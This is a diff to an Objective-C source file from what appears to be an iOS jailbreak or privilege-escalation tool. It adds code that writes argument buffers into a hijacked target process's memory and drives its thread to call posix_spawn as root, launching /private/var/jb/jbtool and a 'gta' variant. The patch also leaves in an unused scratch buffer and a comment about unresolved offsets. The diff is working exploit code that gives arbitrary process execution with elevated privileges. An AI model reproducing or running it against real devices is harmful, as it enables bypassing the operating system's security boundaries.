@@ -9357,6 +9357,64 @@ static BOOL RCDuoRunRootOps(
                 logger, error, (label))) return NO; \
     } while (0)
 
+    if ([NSProcessInfo.processInfo.arguments
+            containsObject:@"--rc-compact-spawn"]) {
+        uint64_t mallocF = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "malloc");
+        uint64_t spawnF = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "posix_spawn");
+        uint64_t usleepF = (uint64_t)(uintptr_t)dlsym(RTLD_DEFAULT, "usleep");
+        if (!mallocF || !spawnF || !usleepF) {
+            if (error) *error = RCError(174, @"compact spawn symbols missing");
+            return NO;
+        }
+        arguments[0] = arguments[1] = arguments[2] = arguments[3] = 0;
+        RC_ROOT_CALL(getuidFn, 0, @"compact:getuid");
+        RCLog(logger, @"RC DUO COMPACT getuid=%u", (unsigned)result);
+
+        arguments[0] = 0x100;
+        RC_ROOT_CALL(mallocFn, 1, @"compact:malloc");
+        uint64_t cbuf = result;
+        if (!cbuf) {
+            if (error) *error = RCError(175, @"compact malloc failed");
+            return NO;
+        }
+        NSString *tag = @"lch";
+        NSArray<NSString *> *argsArr = NSProcessInfo.processInfo.arguments;
+        NSUInteger ti = [argsArr indexOfObject:@"--rc-spawn-tag"];
+        if (ti != NSNotFound && ti + 1 < argsArr.count) tag = argsArr[ti + 1];
+        NSString *targetBin = @"/private/var/jb/jbtool";
+        NSUInteger pi = [argsArr indexOfObject:@"--rc-spawn-path"];
+        if (pi != NSNotFound && pi + 1 < argsArr.count) targetBin = argsArr[pi + 1];
+
+        uint8_t b[80];
+        memset(b, 0, sizeof b);
+        strncpy((char *)b, targetBin.fileSystemRepresentation, 0x17);
+        strncpy((char *)(b + 0x18), tag.UTF8String, 7);
+        uint64_t *qp = (uint64_t *)(b + 0x20);
+        qp[0] = cbuf;          // argv[0]
+        qp[1] = cbuf + 0x18;   // argv[1] = tag
+        qp[2] = 0;             // argv[2] = NULL; b+0x38 doubles as envp[0]=NULL
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, cbuf, b, sizeof b,
+                setjmpFn, logger, error)) return NO;
+
+        arguments[0] = cbuf + 0x40; // pidSlot at 0x40, envp at 0x38 (NULL)
+        arguments[1] = cbuf;
+        arguments[2] = 0;
+        arguments[3] = 0;
+        arguments[4] = cbuf + 0x20;
+        arguments[5] = cbuf + 0x38;
+        arguments[6] = arguments[7] = 0;
+        RC_ROOT_CALL(spawnF, 6, @"compact:posix_spawn");
+        long long rc = (long long)result;
+
+        arguments[0] = 500000;
+        arguments[1] = arguments[2] = arguments[3] = 0;
+        RC_ROOT_CALL(usleepF, 1, @"compact:usleep");
+        RCLog(logger, @"RC DUO COMPACT posix_spawn(%s) rc=%lld",
+              targetBin.UTF8String, rc);
+        return YES;
+    }
+
     RC_ROOT_CALL(getuidFn, 0, @"root:getuid");
     unsigned uid = (unsigned)result;
     RC_ROOT_CALL(geteuidFn, 0, @"root:geteuid");
@@ -9482,9 +9540,29 @@ static BOOL RCDuoRunRootOps(
             exceptionPort, pending, pendingActive, sb, stage, sizeof stage,
             setjmpFn, logger, error)) return NO;
 
+    // Place gta strings/pointers into unused stage gap 0x288..0x2f0
+    {
+        char extra[120];
+        memset(extra, 0, sizeof extra);
+        strcpy(extra + 0x00, "/private/var/jb/jbtool-gta"); // at 0x2c0
+        strcpy(extra + 0x20, "gta");                        // at 0x2e0
+        uint64_t avG[3] = {sb + 0x2c0, sb + 0x2e0, 0};      // at 0x288
+        memcpy(extra + 0x40, avG, sizeof avG);              // 0x2c8? fix offsets below
+        // Build exact 0x68-byte patch buffer starting at sb+0x288:
+        uint8_t pat[0x68];
+        memset(pat, 0, sizeof pat);
+        uint64_t avp[3] = {sb + 0x2c0, sb + 0x2e0, 0};
+        memcpy(pat + 0x00, avp, sizeof avp);                // sb+0x288
+        strcpy((char *)pat + (0x2c0 - 0x288), "/private/var/jb/jbtool-gta");
+        strcpy((char *)pat + (0x2e0 - 0x288), "gta");
+        if (!RCDuoWriteTargetBuffer(signer, targetThread, targetOriginalOptions,
+                exceptionPort, pending, pendingActive, sb + 0x288, pat, sizeof pat,
+                setjmpFn, logger, error)) return NO;
+        (void)extra;
+    }
     uint64_t pidAddr = sb + 0x280;
     uint64_t faAddr = sb + 0x300;
-    long long rcB=0, rcD=0, rcM=0, rcN=0;
+    long long rcB=0, rcD=0, rcM=0, rcN=0, rcG=0;
 
     arguments[0]=pidAddr; arguments[1]=sb+0x000; arguments[2]=0; arguments[3]=0;
     arguments[4]=sb+0x200; arguments[5]=sb+0x250; arguments[6]=arguments[7]=0;
@@ -9494,6 +9572,11 @@ static BOOL RCDuoRunRootOps(
     arguments[1]=sb+0x080; arguments[4]=sb+0x218;
     RC_ROOT_CALL(spawnFn, 6, @"spawn:jbdir");
     rcD = (long long)result;
+
+    arguments[0]=pidAddr; arguments[1]=sb+0x2c0; arguments[2]=0; arguments[3]=0;
+    arguments[4]=sb+0x288; arguments[5]=sb+0x250; arguments[6]=arguments[7]=0;
+    RC_ROOT_CALL(spawnFn, 6, @"spawn:gta");
+    rcG = (long long)result;
 
     // 3) /sbin/mount -> mount.txt
     {
@@ -9544,8 +9627,8 @@ static BOOL RCDuoRunRootOps(
             RC_ROOT_CALL(usleepFn, 1, @"usleep");
         }
     }
-    RCLog(logger, @"RC DUO ROOT BATCH rcB(bpath)=%lld rcD(jbdir)=%lld rcM(mount)=%lld rcN(netstatDYLD)=%lld",
-          rcB, rcD, rcM, rcN);
+    RCLog(logger, @"RC DUO ROOT BATCH rcB(bpath)=%lld rcD(jbdir)=%lld rcG(gta)=%lld rcM(mount)=%lld rcN(netstatDYLD)=%lld",
+          rcB, rcD, rcG, rcM, rcN);
 #undef RC_ROOT_CALL
     return YES;
 }
